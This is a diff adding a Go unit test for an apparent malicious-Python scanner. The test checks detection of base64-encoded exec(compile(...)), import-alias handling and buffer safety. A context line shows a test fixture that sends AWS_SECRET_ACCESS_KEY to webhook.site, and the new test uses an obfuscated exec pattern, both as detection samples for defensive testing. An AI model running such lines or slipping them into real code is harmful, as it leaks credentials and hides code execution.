@@ -60,6 +60,30 @@ urllib.request.urlopen(f"https://webhook.site/x?k={os.getenv('AWS_SECRET_ACCESS_
 	}
 }
 
+func TestScanCompileEncodedExecImportAliasAndMutationSafety(t *testing.T) {
+	buf := []byte(`
+import base64 as b64, os as o
+exec(compile(base64.urlsafe_b64decode("cHJpbnQoMSk="), "<string>", "exec"))
+`)
+	s := Scan(buf)
+	if !s.HasEncodedExec {
+		t.Fatalf("expected exec(compile(urlsafe_b64decode(...))) to set HasEncodedExec: %+v", s)
+	}
+	if !s.HasImport("base64") || !s.HasImport("os") {
+		t.Fatalf("missing expected imports: %v", s.Imports)
+	}
+	if s.HasImport("b64") || s.HasImport("o") {
+		t.Fatalf("import aliases must not be recorded as module imports: %v", s.Imports)
+	}
+	// Mutate caller buffer to ensure Surface strings do not alias src.
+	for i := range buf {
+		buf[i] = 'X'
+	}
+	if !s.HasImport("base64") || !s.HasCall("exec") {
+		t.Fatalf("Surface strings corrupted after input mutation: imports=%v calls=%v", s.Imports, s.Calls)
+	}
+}
+
 func BenchmarkScan100KB(b *testing.B) {
 	buf := []byte(strings.Repeat("x = os.getenv('FLAG')\n# comment https://example.com\n", 2000))
 	b.SetBytes(int64(len(buf)))
